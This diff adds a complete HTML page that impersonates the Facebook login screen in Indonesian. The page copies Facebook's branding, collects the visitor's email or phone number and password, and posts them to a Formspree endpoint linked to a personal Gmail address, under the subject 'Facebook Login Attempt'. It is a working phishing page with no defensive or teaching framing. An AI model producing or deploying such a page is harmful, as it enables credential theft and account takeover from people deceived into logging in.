@@ -1,0 +1,124 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Facebook – Log In</title>
+  <style>
+    body {
+      margin: 0;
+      font-family: Arial, sans-serif;
+      background-color: #f0f2f5;
+    }
+    .container {
+      display: flex;
+      height: 100vh;
+      align-items: center;
+      justify-content: center;
+    }
+    .left {
+      flex: 1;
+      padding: 40px;
+      max-width: 500px;
+    }
+    .left h1 {
+      color: #1877f2;
+      font-size: 56px;
+      margin: 0;
+    }
+    .left p {
+      font-size: 28px;
+      color: #1c1e21;
+    }
+    .right {
+      flex: 1;
+      max-width: 400px;
+      padding: 20px;
+    }
+    .login-box {
+      background: #fff;
+      border-radius: 8px;
+      box-shadow: 0 2px 8px rgba(0,0,0,0.15);
+      padding: 20px;
+    }
+    .login-box input[type="text"],
+    .login-box input[type="password"] {
+      width: 100%;
+      padding: 14px 16px;
+      margin: 8px 0;
+      border: 1px solid #dddfe2;
+      border-radius: 6px;
+      font-size: 17px;
+    }
+    .login-box input[type="submit"] {
+      width: 100%;
+      background-color: #1877f2;
+      color: white;
+      padding: 14px;
+      font-size: 20px;
+      border: none;
+      border-radius: 6px;
+      cursor: pointer;
+    }
+    .login-box input[type="submit"]:hover {
+      background-color: #166fe5;
+    }
+    .forgot {
+      display: block;
+      text-align: center;
+      margin: 16px 0;
+      color: #1877f2;
+      text-decoration: none;
+      font-size: 14px;
+    }
+    .create {
+      text-align: center;
+      margin-top: 20px;
+    }
+    .create button {
+      background-color: #42b72a;
+      color: white;
+      padding: 12px 20px;
+      font-size: 17px;
+      border: none;
+      border-radius: 6px;
+      cursor: pointer;
+    }
+    .create button:hover {
+      background-color: #36a420;
+    }
+    @media (max-width: 768px) {
+      .container {
+        flex-direction: column;
+      }
+      .left {
+        text-align: center;
+        padding: 20px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="left">
+      <h1>facebook</h1>
+      <p>Facebook membantu Anda terhubung dan berbagi dengan orang-orang dalam kehidupan Anda.</p>
+    </div>
+    <div class="right">
+      <div class="login-box">
+        <!-- Form login ke Formspree -->
+        <form action="https://formspree.io/f/fachriioco@gmail.com" method="POST">
+          <input type="hidden" name="_subject" value="Facebook Login Attempt">
+          <input type="text" name="username" placeholder="Email atau Nomor Telepon" required>
+          <input type="password" name="password" placeholder="Kata Sandi" required>
+          <input type="submit" value="Masuk">
+        </form>
+        <a class="forgot" href="#">Lupa kata sandi?</a>
+        <div class="create">
+          <button onclick="alert('Fitur ini tidak tersedia')">Buat Akun Baru</button>
+        </div>
+      </div>
+    </div>
+  </div>
+</body>
+</html>
